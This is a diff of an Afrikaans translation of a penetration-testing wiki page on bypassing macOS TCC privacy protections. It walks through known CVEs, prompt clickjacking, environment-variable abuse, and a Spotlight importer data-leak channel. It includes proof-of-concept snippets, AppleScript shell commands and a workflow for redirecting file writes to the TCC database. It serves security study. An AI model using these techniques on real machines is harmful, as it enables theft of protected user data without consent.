@@ -1,14 +1,14 @@
-# macOS TCC Bypasses
+# <span class="translation-source-anchor" id="macos-tcc-bypasses"></span>macOS TCC-omseilings
 
 {{#include ../../../../../banners/hacktricks-training.md}}
 
 Vir TCC-toestemmingberging en die toeskrywing van Automation-sender/teiken, sien die [macOS TCC-oorsig](../index.html#identify-apple-events-sender-and-target-grants).
 
-## Volgens funksionaliteit
+## <span class="translation-source-anchor" id="by-functionality"></span>Volgens funksionaliteit
 
-### Write Bypass
+### <span class="translation-source-anchor" id="write-bypass"></span>Omseiling van skryftoegang
 
-Dit is nie ’n bypass nie, dis net hoe TCC werk: **Dit beskerm nie teen skryf nie**. As Terminal **nie toegang het om die Desktop van ’n gebruiker te lees nie, kan dit steeds daarin skryf**:
+Dit is nie ’n omseiling nie, dis bloot hoe TCC werk: **Dit beskerm nie teen skryf nie**. As Terminal **nie toegang het om die lessenaar van ’n gebruiker te lees nie, kan dit steeds daarin skryf**:
 
 ```shell-session
 username@hostname ~ % ls Desktop
@@ -20,62 +20,62 @@ username@hostname ~ % cat Desktop/lalala
 asd
 ```
 
-Die **uitgebreide attribuut `com.apple.macl`** word by die nuwe **lêer** gevoeg om die **skeppersprogram** toegang te gee om dit te lees.<sup>[[2]](#references)</sup>
+Die **uitgebreide kenmerk `com.apple.macl`** word by die nuwe **lêer** gevoeg om die **program wat dit geskep het** leesregte te gee.<sup>[[2]](#references)</sup>
 
-### TCC ClickJacking
+### <span class="translation-source-anchor" id="tcc-clickjacking"></span>TCC-klikjakkals
 
-Dit is moontlik om **’n venster oor die TCC-aanporboodskap te plaas** sodat die gebruiker dit **aanvaar** sonder om dit agter te kom. Jy kan ’n PoC vind by [**TCC-ClickJacking**](https://github.com/breakpointHQ/TCC-ClickJacking)**.**<sup>[[18]](#references)</sup>
+Dit is moontlik om **’n venster oor die TCC-aanporboodskap te plaas** sodat die gebruiker dit **aanvaar** sonder om dit agter te kom. Jy kan ’n PoC vind in [**TCC-ClickJacking**](https://github.com/breakpointHQ/TCC-ClickJacking).<sup>[[18]](#references)</sup>
 
 <figure><img src="broken-reference" alt=""><figcaption><p><a href="https://github.com/breakpointHQ/TCC-ClickJacking/raw/main/resources/clickjacking.jpg">https://github.com/breakpointHQ/TCC-ClickJacking/raw/main/resources/clickjacking.jpg</a></p></figcaption></figure>
 
-### TCC-versoek onder ’n arbitrêre naam
+### <span class="translation-source-anchor" id="tcc-request-by-arbitrary-name"></span>TCC-versoek onder ’n arbitrêre naam
 
-’n Aanvaller kan **programme met enige naam skep** (bv. Finder, Google Chrome...) in die **`Info.plist`** en dit toegang laat versoek tot ’n TCC-beskermde ligging. Die gebruiker sal dink dat die wettige toepassing hierdie toegang versoek.\
-Boonop is dit moontlik om **die wettige program uit die Dock te verwyder en die vals een daarop te plaas**, sodat wanneer die gebruiker op die vals een klik (wat dieselfde ikoon kan gebruik), dit die wettige een kan oproep, TCC-toestemmings kan versoek en malware kan uitvoer. Die gebruiker sal dan glo dat die wettige toepassing toegang versoek het.<sup>[[2]](#references)</sup>
+’n Aanvaller kan **programme met enige naam skep** (bv. Finder, Google Chrome...) in die **`Info.plist`** en dit laat versoek om toegang tot ’n TCC-beskermde ligging. Die gebruiker sal dink dat die wettige toepassing hierdie toegang versoek.\
+Verder is dit moontlik om **die wettige toepassing uit die Dock te verwyder en die vals een daar te plaas**, sodat dit, wanneer die gebruiker op die vals een klik (wat dieselfde ikoon kan gebruik), die wettige toepassing kan aanroep, TCC-toestemmings kan versoek en wanware kan uitvoer, waardeur die gebruiker glo dat die wettige toepassing die toegang versoek het.<sup>[[2]](#references)</sup>
 
 <figure><img src="https://lh7-us.googleusercontent.com/Sh-Z9qekS_fgIqnhPVSvBRmGpCXCpyuVuTw0x5DLAIxc2MZsSlzBOP7QFeGo_fjMeCJJBNh82f7RnewW1aWo8r--JEx9Pp29S17zdDmiyGgps1hH9AGR8v240m5jJM8k0hovp7lm8ZOrbzv-RC8NwzbB8w=s2048" alt="" width="375"><figcaption></figcaption></figure>
 
-Meer inligting en ’n PoC by:
+Meer inligting en PoC by:
 
 
 {{#ref}}
 ../../../macos-privilege-escalation.md
 {{#endref}}
 
-### SSH Bypass
+### <span class="translation-source-anchor" id="ssh-bypass"></span>SSH-omseiling
 
-By verstek het toegang via **SSH vroeër "Full Disk Access" gehad**. Om dit te deaktiveer, moet dit gelys wees, maar gedeaktiveer (as jy dit van die lys verwyder, word daardie voorregte nie verwyder nie):<sup>[[2]](#references)</sup>
+By verstek het toegang via **SSH vroeër “Volledige skyftoegang” gehad**. Om dit te deaktiveer, moet dit in die lys verskyn, maar gedeaktiveer wees (as jy dit uit die lys verwyder, word daardie voorregte nie verwyder nie):<sup>[[2]](#references)</sup>
 
-![TCC-versoek onder ’n arbitrêre naam - SSH Bypass: By verstek het toegang via SSH vroeër "Full Disk Access" gehad. Om dit te deaktiveer, moet dit gelys wees, maar gedeaktiveer (as jy dit...](<../../../../../images/image (1077).png>)
+![TCC-versoek onder ’n arbitrêre naam - SSH-omseiling: By verstek het toegang via SSH vroeër “Volledige skyftoegang” gehad. Om dit te deaktiveer, moet dit in die lys verskyn, maar gedeaktiveer wees (as jy dit...](<../../../../../images/image (1077).png>)
 
-Hier kan jy voorbeelde vind van hoe sommige **malware hierdie beskerming kon omseil**:
+Hier is voorbeelde van hoe sommige **wanware hierdie beskerming kon omseil**:
 
 - [https://www.jamf.com/blog/zero-day-tcc-bypass-discovered-in-xcsset-malware/](https://www.jamf.com/blog/zero-day-tcc-bypass-discovered-in-xcsset-malware/) <sup>[[9]](#references)</sup>
 
 > [!CAUTION]
-> Let daarop dat jy nou **Full Disk Access** nodig het om SSH te kan aktiveer.
+> Let daarop dat jy nou **Volledige skyftoegang** nodig het om SSH te kan aktiveer
 
-### Hanteer uitbreidings - CVE-2022-26767
+### <span class="translation-source-anchor" id="handle-extensions---cve-2022-26767"></span>Hanteer uitbreidings - CVE-2022-26767
 
-Die attribuut **`com.apple.macl`** word aan lêers toegeken om **’n sekere toepassing toestemming te gee om dit te lees.** Hierdie attribuut word gestel wanneer ’n lêer **gesleep en neergesit** word op ’n toepassing, of wanneer ’n gebruiker ’n lêer **dubbelklik** om dit met die **verstektoepassing** oop te maak.
+Die kenmerk **`com.apple.macl`** word aan lêers toegeken om **’n sekere toepassing toestemming te gee om dit te lees.** Hierdie kenmerk word gestel wanneer ’n lêer oor ’n toepassing **gesleep\&en neergesit** word, of wanneer ’n gebruiker ’n lêer **dubbeldruk** om dit met die **verstektoepassing** oop te maak.
 
-’n Gebruiker kan dus **’n kwaadwillige toepassing registreer** om alle uitbreidings te hanteer en Launch Services oproep om enige lêer **oop te maak** (sodat die kwaadwillige lêer toestemming kry om dit te lees).<sup>[[23]](#references)</sup>
+’n Gebruiker kan dus **’n kwaadwillige toepassing registreer** om alle uitbreidings te hanteer en Launch Services aanroep om enige lêer **oop te maak** (sodat die kwaadwillige toepassing toestemming kry om dit te lees).<sup>[[23]](#references)</sup>
 
 ### iCloud
 
-Met die entitlement **`com.apple.private.icloud-account-access`** is dit moontlik om met die **`com.apple.iCloudHelper`** XPC-diens te kommunikeer, wat **iCloud-tokens sal verskaf**.
+Met die regte **`com.apple.private.icloud-account-access`** is dit moontlik om met die **`com.apple.iCloudHelper`** XPC-diens te kommunikeer, wat **iCloud-tokens sal verskaf**.
 
-**iMovie** en **Garageband** het hierdie entitlement en ander gehad wat dit toegelaat het.
+**iMovie** en **Garageband** het hierdie regte en ander gehad wat dit toegelaat het.
 
-Vir meer **inligting** oor die exploit om **iCloud-tokens** met daardie entitlement te bekom, kyk na die praatjie: [**#OBTS v5.0: "What Happens on your Mac, Stays on Apple's iCloud?!" - Wojciech Regula**](https://www.youtube.com/watch?v=_6e2LhmxVc0)<sup>[[10]](#references)</sup>
+Vir meer **inligting** oor die uitbuiting om **iCloud-tokens te kry** deur middel van daardie regte, kyk na die praatjie: [**#OBTS v5.0: "What Happens on your Mac, Stays on Apple's iCloud?!" - Wojciech Regula**](https://www.youtube.com/watch?v=_6e2LhmxVc0)<sup>[[10]](#references)</sup>
 
-### Spotlight importer leakage via Darwin-notifikasiename
+### <span class="translation-source-anchor" id="spotlight-importer-leakage-via-darwin-notification-names"></span>Spotlight-invoerderlek via Darwin-kennisgewingname
 
-’n Spotlight importer kan die lêer lees wat Spotlight aan sy `GetMetadataForFile`-terugroepfunksie deurgee, selfs wanneer ’n gewone proses sonder Full Disk Access dit nie kan lees nie. Anders as [kode-inspuiting in ’n TCC-gemagtigde proses](../macos-tcc-credential-and-data-theft.md), vereis dit ’n plaaslike vastrapplek wat ’n importer kan installeer, asook ’n ooreenstemmende Spotlight-indekseringsgebeurtenis. Die importer is in ’n sandbox, maar Darwin-notifikasies wat net ’n naam bevat, kan grepe na ’n luisteraar buite daardie sandbox stuur. Dit is ’n data-leak-kanaal, nie ’n roete na root of arbitrêre lêertoegang vanuit die importer nie.<sup>[[24]](#references)</sup>
+’n Spotlight-invoerder kan die lêer lees wat Spotlight aan sy `GetMetadataForFile`-terugroepfunksie deurgee, selfs wanneer ’n gewone proses sonder volle skyftoegang dit nie kan lees nie. Anders as [kode-inspuiting in ’n TCC-gemagtigde proses](../macos-tcc-credential-and-data-theft.md), vereis dit ’n plaaslike vastrapplek wat ’n invoerder kan installeer, asook ’n ooreenstemmende Spotlight-indekseringsgebeurtenis. Die invoerder is in ’n sandbox, maar Darwin-kennisgewings wat net name bevat, kan grepe na ’n luisteraar buite daardie sandbox dra. Dit is ’n datalek-kanaal, nie ’n roete na worteltoegang of arbitrêre lêertoegang vanuit die invoerder nie.<sup>[[24]](#references)</sup>
 
-Verklaar die teikenlêertipe onder `CFBundleDocumentTypes` → `LSItemContentTypes` in die importer se `Info.plist`, en installeer dan die bundle in `~/Library/Spotlight/` of ’n toepassing se `Contents/Library/Spotlight/`. Kontroleer die registrasie met `mdimport -L`. Die [Spotlight importer-afdeling](../../../../macos-auto-start-locations.md#spotlight-plugins) bespreek waar bundles geplaas word en hoe lêertipes ooreenstem. Die importer ontvang slegs lêers waarvoor Spotlight dit kies; ’n bestaande importer geniet oor die algemeen voorrang. Op macOS 26 Tahoe het `mdimport -i` volgens die gerapporteerde toetse nie betroubaar onmiddellike rekursiewe indeksering afgedwing nie, terwyl `mdimport -r ~/Library/Spotlight/Spotlight.mdimporter` ’n versoek gerig het om UTIs wat deur daardie importer opgeëis word, weer in te voer.<sup>[[24]](#references)</sup>
+Verklaar die teikenlêertipe onder `CFBundleDocumentTypes` → `LSItemContentTypes` in die invoerder se `Info.plist`, en installeer dan die bondel in `~/Library/Spotlight/` of ’n toepassing se `Contents/Library/Spotlight/`. Kontroleer registrasie met `mdimport -L`. Die [Spotlight-invoerder-afdeling](../../../../macos-auto-start-locations.md#spotlight-plugins) behandel bondelplasing en lêertipepassing. Die invoerder ontvang slegs lêers waarvoor Spotlight dit kies; ’n bestaande invoerder geniet gewoonlik voorkeur. Op macOS 26 Tahoe het `mdimport -i` volgens die gerapporteerde toetse nie betroubaar onmiddellike rekursiewe indeksering afgedwing nie, terwyl `mdimport -r ~/Library/Spotlight/Spotlight.mdimporter` ’n versoek gerig het om UTIs wat deur daardie invoerder opgeëis word, weer in te voer.<sup>[[24]](#references)</sup>
 
-Vir ’n kanaaltoets, begin ’n luisteraar buite die sandbox met `notifyutil -w TEST_TEST_TEST`, en plaas dan ’n notifikasie met `CFNotificationCenterGetDarwinNotifyCenter()` en `NULL` as objek en `userInfo`. Anders as ’n verspreide notifikasie met ’n `userInfo`-lading, het die Darwin-notifikasie net sy naam. Vir binêre data, registreer die eksterne luisteraar vir desimale name `0` tot `255` met `notify_register_dispatch`; koppel elke terugroepfunksie se registrasie aan sy greepwaarde. Lees binne `GetMetadataForFile` slegs die Spotlight-verskafde `pathToFile` en stuur elke greep as ’n desimale notifikasienaam:<sup>[[24]](#references)</sup>
+Begin vir ’n kanaaltoets ’n luisteraar buite die sandbox met `notifyutil -w TEST_TEST_TEST`, en stuur dan ’n kennisgewing met `CFNotificationCenterGetDarwinNotifyCenter()` en ’n `NULL`-objek en `userInfo`. Anders as ’n verspreide kennisgewing met ’n `userInfo`-loonvrag, het die Darwin-kennisgewing slegs sy naam. Vir binêre data, registreer die eksterne luisteraar vir desimale name `0` tot `255` met `notify_register_dispatch`; koppel elke terugroepfunksie se registrasie aan sy greepwaarde. Lees binne `GetMetadataForFile` slegs die Spotlight-verskafte `pathToFile` en stuur elke greep as ’n desimale kennisgewingnaam:<sup>[[24]](#references)</sup>
 
 ```objectivec
 NSData *data = readBytes(pathToFile); // helper reading Spotlight's selected file
@@ -89,26 +89,26 @@ for (NSUInteger i = 0; i < data.length; i++) {
 }
 ```
 
-Die listener rekonstrueer die byte-volgorde eerder as om die TCC-beskermde lêer self te lees. Die gepubliseerde PoC het die eerste 64 bytes van `knowledgeC.db` vanaf ’n terminal sonder FDA herstel, met SIP geaktiveer op macOS 26. Dit is lae-bandwydte en nie ’n betroubare metode vir grootmaatkopiëring nie: Spotlight indekseer of herindekseer moontlik nie ’n teikenlêer nie, en gelyktydige importer-instansies kan kennisgewingstrome deurmekaar vleg. Sien [macOS Sandbox Debug & Bypass](../../macos-sandbox/macos-sandbox-debug-and-bypass/) vir ander sandbox-grensmeganismes.<sup>[[24]](#references)</sup>
+Die luisteraar rekonstrueer die grepreeks in plaas daarvan om self die TCC-beskermde lêer te lees. Die gepubliseerde PoC het die eerste 64 grepe van `knowledgeC.db` van ’n terminaal sonder FDA teruggekry, met SIP geaktiveer op macOS 26. Dit is ’n laebandwydte-kanaal en nie ’n betroubare metode vir grootmaatkopiëring nie: Spotlight sal dalk nie ’n teikenlêer indekseer of herindekseer nie, en gelyktydige invoerderinstansies kan kennisgewingstrome deurmekaar laat loop. Sien [macOS Sandbox Debug & Bypass](../../macos-sandbox/macos-sandbox-debug-and-bypass/) vir ander meganismes wat sandbox-grense oorbrug.<sup>[[24]](#references)</sup>
 
-### kTCCServiceAppleEvents / Automation
+### <span class="translation-source-anchor" id="ktccserviceappleevents--automation"></span>kTCCServiceAppleEvents / Outomatisering
 
-’n App met die **`kTCCServiceAppleEvents`**-toestemming sal **ander Apps kan beheer**. Dit beteken dat dit moontlik **die toestemmings wat aan die ander Apps toegeken is, kan misbruik**.<sup>[[2]](#references)</sup>
+’n Toepassing met die **`kTCCServiceAppleEvents`** -toestemming sal **ander toepassings kan beheer**. Dit beteken dat dit **die toestemmings wat aan die ander toepassings verleen is, kan misbruik**.<sup>[[2]](#references)</sup>
 
-Vir meer inligting oor Apple Scripts, kyk na:
+Vir meer inligting oor Apple-skripte, kyk na:
 
 
 {{#ref}}
 macos-apple-scripts.md
 {{#endref}}
 
-Byvoorbeeld, as ’n App **Automation-toestemming oor `iTerm`** het, soos in hierdie voorbeeld waar **`Terminal`** toegang tot iTerm het:
+Byvoorbeeld, as ’n app **outomatiseringstoestemming oor `iTerm`** het, byvoorbeeld in hierdie voorbeeld, het **`Terminal`** toegang tot iTerm:
 
 <figure><img src="../../../../../images/image (981).png" alt=""><figcaption></figcaption></figure>
 
-#### Oor iTerm
+#### <span class="translation-source-anchor" id="over-iterm"></span>Oor iTerm
 
-Terminal, wat nie FDA het nie, kan iTerm, wat wel FDA het, oproep en dit gebruik om aksies uit te voer:
+Terminal, wat nie FDA het nie, kan iTerm aanroep, wat dit wel het, en dit gebruik om aksies uit te voer:
 
 ```applescript:iterm.script
 tell application "iTerm"
@@ -126,9 +126,9 @@ end tell
 osascript iterm.script
 ```
 
-#### Via Finder
+#### <span class="translation-source-anchor" id="over-finder"></span>Oor Finder
 
-Of as ’n App toegang via Finder het, kan dit ’n script soos hierdie een uitvoer:
+Of as ’n app toegang tot Finder het, kan dit ’n skrip soos hierdie een uitvoer:
 
 ```applescript
 set a_user to do shell script "logname"
@@ -140,14 +140,14 @@ end tell
 do shell script "rm " & POSIX path of (copyFile as alias)
 ```
 
-## Volgens app se gedrag
+## <span class="translation-source-anchor" id="by-app-behaviour"></span>Volgens app-gedrag
 
 ### CVE-2020–9934 - TCC <a href="#c19b" id="c19b"></a>
 
-Die userland **tccd daemon** het die **`HOME`**-**env**-veranderlike gebruik om toegang tot die TCC-gebruikersdatabasis te kry by: **`$HOME/Library/Application Support/com.apple.TCC/TCC.db`**
+Die gebruikerruimte-**tccd-daemon** het die **`HOME`** -**omgewings** veranderlike gebruik om die TCC-gebruikersdatabasis hier te bereik: **`$HOME/Library/Application Support/com.apple.TCC/TCC.db`**
 
-Volgens [hierdie Stack Exchange-plasing](https://stackoverflow.com/questions/135688/setting-environment-variables-on-os-x/3756686#3756686), en omdat die TCC-daemon via `launchd` binne die huidige gebruiker se domein loop, is dit moontlik om **alle omgewingsveranderlikes** wat daaraan oorgedra word, te **beheer**.<sup>[[19]](#references)</sup>\
-’n **Aanvaller kan dus die `$HOME`-omgewingsveranderlike** in **`launchctl`** stel sodat dit na ’n **beheerde** **gids** wys, die **TCC**-daemon **herbegin** en dan die **TCC-databasis direk wysig** om aan homself **elke beskikbare TCC-regte** toe te ken sonder om ooit die eindgebruiker te vra.<sup>[[1]](#references)</sup>\
+Volgens [hierdie Stack Exchange-plasing](https://stackoverflow.com/questions/135688/setting-environment-variables-on-os-x/3756686#3756686), en omdat die TCC-daemon via `launchd` binne die huidige gebruiker se domein loop, is dit moontlik om **alle omgewingsveranderlikes te beheer** wat daaraan deurgegee word.<sup>[[19]](#references)</sup>\
+Dus kon ’n **aanvaller die `$HOME`-omgewings** veranderlike in **`launchctl`** stel om na ’n **beheerde** **gids** te wys, die **TCC** -daemon **herbegin** , en dan die **TCC-databasis direk wysig** om homself **elke beskikbare TCC-reg** te gee sonder om die eindgebruiker ooit te vra.<sup>[[1]](#references)</sup>\
 PoC:
 
 ```bash
@@ -177,125 +177,125 @@ X'fade0c000000003000000001000000060000000200000012636f6d2e6170706c652e5465726d69
 $> ls ~/Documents
 ```
 
-### CVE-2021-30761 - Notes
+### <span class="translation-source-anchor" id="cve-2021-30761---notes"></span>CVE-2021-30761 - Notas
 
-Notes het toegang gehad tot TCC-beskermde liggings, maar ’n nuutgeskepte nota is **in ’n nie-beskermde ligging gestoor**. ’n Aanvaller kon Notes dus vra om ’n beskermde lêer na ’n nota te kopieer en daarna toegang tot die resulterende data vanaf die nie-beskermde ligging kry:
+Notas het toegang gehad tot TCC-beskermde liggings, maar ’n nuutgeskepte nota is **op ’n nie-beskermde ligging gestoor**. ’n Aanvaller kon Notes dus vra om ’n beskermde lêer na ’n nota te kopieer en dan die resulterende data vanaf die nie-beskermde ligging te verkry:
 
 <figure><img src="../../../../../images/image (476).png" alt=""><figcaption></figcaption></figure>
 
-### CVE-2021-30782 - Translocation
+### <span class="translation-source-anchor" id="cve-2021-30782---translocation"></span>CVE-2021-30782 - Translokasie
 
-Die binary `/usr/libexec/lsd` met die library `libsecurity_translocate` het die entitlement `com.apple.private.nullfs_allow` gehad, wat dit toegelaat het om **nullfs**-mounts te skep, en die entitlement `com.apple.private.tcc.allow` met **`kTCCServiceSystemPolicyAllFiles`** om toegang tot elke lêer te kry.
+Die binêre lêer `/usr/libexec/lsd` met die biblioteek `libsecurity_translocate` het die reg `com.apple.private.nullfs_allow` gehad, wat dit toegelaat het om ’n **nullfs** -montering te skep, en het die reg `com.apple.private.tcc.allow` gehad met **`kTCCServiceSystemPolicyAllFiles`** om toegang tot alle lêers te verkry.
 
-Dit was moontlik om die quarantine-attribuut by "Library" te voeg, die **`com.apple.security.translocation`** XPC-diens aan te roep, en dan sou dit Library karteer na **`$TMPDIR/AppTranslocation/d/d/Library`**, waar al die dokumente binne Library **toeganklik** sou wees.
+Dit was moontlik om die kwarantynkenmerk by “Library” te voeg, die **`com.apple.security.translocation`** -XPC-diens aan te roep, waarna dit Library na **`$TMPDIR/AppTranslocation/d/d/Library`** sou karteer, waar toegang tot al die dokumente binne Library **verkry** kon word.
 
-### CVE-2024-44131 - FileProvider symlink race
+### <span class="translation-source-anchor" id="cve-2024-44131---fileprovider-symlink-race"></span>CVE-2024-44131 - FileProvider-simboliese-skakel-resies
 
-Programme wat lêerbewerkings aan ’n **bevoorregte helper** oorlaat (hier **`fileproviderd`** / `Files.app`), kopieer of skuif items **namens die gebruiker**, dus word die kopie met die helper se voorregte uitgevoer eerder as dié van die oproeper.
+Programme wat lêerbewerkings aan ’n **bevoorregte helper** oorlaat (hier **`fileproviderd`** / `Files.app`), kopieer of skuif items **namens die gebruiker**, sodat die kopie met die helper se voorregte uitgevoer word eerder as dié van die oproeper.
 
-Jamf Threat Labs het gewys dat die symlink-validasie wat voor die bewerking uitgevoer word, **uitgerace** kan word: in plaas daarvan om die symlink op die **laaste** padkomponent (wat nagegaan word) te plaas, vervang die aanvaller ’n **tussengids** in die pad **nadat die kopie reeds begin het**. Die bevoorregte helper volg dan die aanvaller-beheerde skakel en lees/skryf na TCC-beskermde liggings **sonder om ooit ’n prompt te wys**.<sup>[[5]](#references)</sup>
+Jamf Threat Labs het gewys dat die simboliese-skakelvalidasie wat voor die bewerking uitgevoer word, **deur ’n resies gekompromitteer** kan word: in plaas daarvan om die simboliese skakel op die **laaste** padkomponent te plaas (wat nagegaan word), vervang die aanvaller ’n **tussenliggende** gids in die pad **nadat die kopie reeds begin het**. Die bevoorregte helper volg dan die aanvallerbeheerde skakel en lees/skryf na TCC-beskermde liggings **sonder om ooit ’n versoekvenster te wys**.<sup>[[5]](#references)</sup>
 
-Gidse wat **nie** deur ’n ewekansige UUID in hul pad beskerm word nie (byvoorbeeld `~/Library/Mobile Documents/com~apple~CloudDocs`), is die maklikste teikens, omdat die aanvaller die volledige pad om die race uit te voer kan voorspel.
+Gidse waarvan die pad **nie** deur ’n ewekansige UUID beskerm word nie (byvoorbeeld `~/Library/Mobile Documents/com~apple~CloudDocs`), is die maklikste teikens, omdat die aanvaller die volledige pad kan voorspel om die resies uit te voer.
 
 > [!TIP]
-> Dit is die algemene patroon waarna jy moet soek: **enige bevoorregte proses wat ’n pad meer as een keer oplos** (check-then-use, of `rename()`/`copyfile()` wat die bron en bestemming afsonderlik oplos) kan uitgerace word deur ’n gids in die middel van die pad te vervang. Slegs `O_NOFOLLOW_ANY`, `openat()` op ’n reeds oopgemaakte gids-FD, of `realpath()` + her-validering sluit die tydvenster werklik.
+> Dit is die algemene patroon waarna jy moet soek: **enige bevoorregte proses wat ’n pad meer as een keer oplos** (kontroleer-dan-gebruik, of `rename()`/`copyfile()` wat die bron en bestemming afsonderlik oplos) kan uitgebuit word deur ’n gids halfpad deur die pad te vervang. Slegs `O_NOFOLLOW_ANY`, `openat()` op ’n reeds oopgemaakte gids-FD, of `realpath()` + herbevestiging sluit die tydvenster werklik.
 
-Meer inligting in [**die Jamf Threat Labs-skrywe**](https://www.jamf.com/blog/tcc-bypass-steals-data-from-icloud/).<sup>[[5]](#references)</sup>
+Meer inligting in [**die Jamf Threat Labs-verslag**](https://www.jamf.com/blog/tcc-bypass-steals-data-from-icloud/).<sup>[[5]](#references)</sup>
 
 ### SQLITE_SQLLOG_DIR
 
-`libsqlite3` kan met `SQLITE_ENABLE_SQLLOG` gebou word, wat ’n logging-hook byvoeg wat deur omgewingsveranderlikes beheer word ([upstream `test_sqllog.c`](https://github.com/sqlite/sqlite/blob/master/src/test_sqllog.c)):<sup>[[6]](#references)</sup>
+`libsqlite3` kan met `SQLITE_ENABLE_SQLLOG` gebou word, wat ’n logboekhaak byvoeg wat deur omgewingsveranderlikes aangedryf word ([upstream `test_sqllog.c`](https://github.com/sqlite/sqlite/blob/master/src/test_sqllog.c)):<sup>[[6]](#references)</sup>
 
-- **`SQLITE_SQLLOG_DIR=path`** – vir **elke databasis wat oopgemaak word**, word ’n **kopie van die databasislêer** en ’n log van die SQL-stellings na `path` geskryf (die gids moet reeds bestaan).
-- **`SQLITE_SQLLOG_REUSE_FILES=0`** – maak **elke keer ’n nuwe kopie** wanneer ’n DB oopgemaak/aangeheg word, eerder as om een te hergebruik.
-- **`SQLITE_SQLLOG_CONDITIONAL`** – log slegs ’n verbinding as ’n `<database>-sqllog`-lêer langs die hoof-DB bestaan.
+- **`SQLITE_SQLLOG_DIR=path`** – vir **elke databasis wat oopgemaak word**, word ’n **kopie van die databasislêer** en ’n logboek van die SQL-stellings in `path` geskryf (die gids moet reeds bestaan).
+- **`SQLITE_SQLLOG_REUSE_FILES=0`** – maak **elke keer ’n nuwe kopie** wanneer ’n databasis oopgemaak of aangeheg word, eerder as om een te hergebruik.
+- **`SQLITE_SQLLOG_CONDITIONAL`** – teken ’n verbinding slegs aan as ’n `<database>-sqllog`-lêer langs die hoofdatabasis bestaan.
 
-As jy hierdie veranderlike in ’n proses kan inspuit wat **FDA** het en SQLite-databasisse oopmaak, sal dit daardie beskermde databasisse graag **na ’n gids onder jou beheer kopieer**. Omdat die bestemmingslêernaam van aanvaller-beheerde data afgelei word, verander ’n **symlink wat by die bestemming geplaas is** dieselfde primitive in ’n **arbitrêre lêerskryf** met die teikenproses se voorregte.
+As jy hierdie veranderlike in ’n proses kan inspuit wat **FDA** het en SQLite-databasisse oopmaak, sal dit met graagte **daardie beskermde databasisse kopieer** na ’n gids wat jy beheer. Omdat die bestemmingslêernaam afgelei word van data wat deur die aanvaller beheer word, verander ’n **simboliese skakel wat by die bestemming geplaas is** dieselfde primitief in ’n **willekeurige lêerskrywing** met die teikenproses se voorregte.
 
 ### **SQLITE_AUTO_TRACE**
 
-As die omgewingsveranderlike **`SQLITE_AUTO_TRACE`** gestel is, sal die library **`libsqlite3.dylib`** al die SQL-navrae begin **log**. Baie toepassings het hierdie library gebruik, dus was dit moontlik om al hul SQLite-navrae te log.<sup>[[22]](#references)</sup>
+As die omgewingsveranderlike **`SQLITE_AUTO_TRACE`** gestel is, sal die biblioteek **`libsqlite3.dylib`** begin om al die SQL-navrae **aan te teken** . Baie toepassings het hierdie biblioteek gebruik, dus was dit moontlik om al hul SQLite-navrae aan te teken.<sup>[[22]](#references)</sup>
 
-Verskeie Apple-toepassings het hierdie library gebruik om toegang tot TCC-beskermde inligting te kry.
+Verskeie Apple-toepassings het hierdie biblioteek gebruik om toegang tot TCC-beskermde inligting te verkry.
 
 ```bash
 # Set this env variable everywhere
 launchctl setenv SQLITE_AUTO_TRACE 1
 ```
 
-### Soek na lêerskryftake wat deur omgewingsveranderlikes beheer word
+### <span class="translation-source-anchor" id="hunting-for-env-var-driven-file-writes"></span>Soek na omgewingsveranderlikegedrewe lêerskrywings
 
-Die twee vorige voorbeelde is gevalle van dieselfde generiese tegniek, en dit is die moeite werd om na meer te soek: **frameworks wat in TCC-bevoorregte apps gelaai word, stel dikwels debug-/logging-omgewingsveranderlikes beskikbaar wat veroorsaak dat die proses ’n lêer skep by ’n pad wat deur die oproeper beheer word**.
+Die twee vorige voorbeelde is gevalle van dieselfde algemene tegniek, en dit is die moeite werd om na meer te soek: **raamwerke wat in TCC-bevoorregte toepassings gelaai word, stel dikwels ontfoutings-/logboekomgewingsveranderlikes beskikbaar wat die proses ’n lêer by ’n pad wat deur die oproeper beheer word, laat skep**.
 
 Werkvloei om hulle te vind:
 
-1. Kies ’n teiken met FDA of ’n ander waardevolle TCC-permissie (`Music`, `TV`, `Terminal`, MDM-agents...) en lys die frameworks waarna dit skakel (`otool -L`, `vmmap`).
-2. Soek deur daardie frameworks vir `getenv`-stringe: `strings -a /System/Library/Frameworks/<X>.framework/<X> | grep -iE '^[A-Z0-9_]{6,}$'`.
-3. Stel kandidaat-veranderlikes met `launchctl setenv NAME /path/you/control`, begin die app en hou dop wat dit op die lêerstelsel doen met `fs_usage -w -f filesys <pid>` of `sudo fs_usage | grep <path>`.
-4. As die proses ’n lêer in jou gids **skep of hernoem**, het jy ’n write primitive: wys die bestemming na ’n symlink (of jaag ’n tussengids, soos in CVE-2024-44131 hierbo) om dit na `~/Library/Application Support/com.apple.TCC/TCC.db` te herlei.
+1. Kies ’n teiken met FDA of ’n ander waardevolle TCC-toestemming (`Music`, `TV`, `Terminal`, MDM-agente...) en lys die raamwerke waarna dit skakel (`otool -L`, `vmmap`).
+2. Deursoek daardie raamwerke vir `getenv`-stringe: `strings -a /System/Library/Frameworks/<X>.framework/<X> | grep -iE '^[A-Z0-9_]{6,}$'`.
+3. Stel kandidaatveranderlikes met `launchctl setenv NAME /path/you/control`, begin die toepassing en kyk wat dit op die lêerstelsel doen met `fs_usage -w -f filesys <pid>` of `sudo fs_usage | grep <path>`.
+4. As die proses ’n lêer in jou gids **skep of hernoem** , het jy ’n skryfprimitief: wys die bestemming na ’n simboliese skakel (of wedloop met ’n tussenliggende gids, soos in CVE-2024-44131 hierbo) om dit na `~/Library/Application Support/com.apple.TCC/TCC.db` te herlei.
 
 > [!TIP]
-> Twee dinge beperk dit. Eerstens word **`DYLD_*`-veranderlikes geïgnoreer vir hardened-runtime-binaries**, tensy die app die [`com.apple.security.cs.allow-dyld-environment-variables`](https://developer.apple.com/documentation/bundleresources/entitlements/com.apple.security.cs.allow-dyld-environment-variables)-entitlement insluit ("’n Booleaanse waarde wat aandui of die app deur dynamic linker-omgewingsveranderlikes beïnvloed mag word, wat jy kan gebruik om code in jou app se proses in te spuit") — sien ook [Notarization: the hardened runtime](https://eclecticlight.co/2021/01/07/notarization-the-hardened-runtime/). Tweedens verwyder Apple individuele framework-debug-veranderlikes namate dit aangemeld word, dus is ’n veranderlike wat op een macOS-vrystelling gewerk het dikwels teen die volgende een weg. As ’n app stilweg weier om te begin nadat jy een gestel het, aanvaar dat daardie veranderlike reeds gefiltreer word.<sup>[[7]](#references)[[8]](#references)</sup>
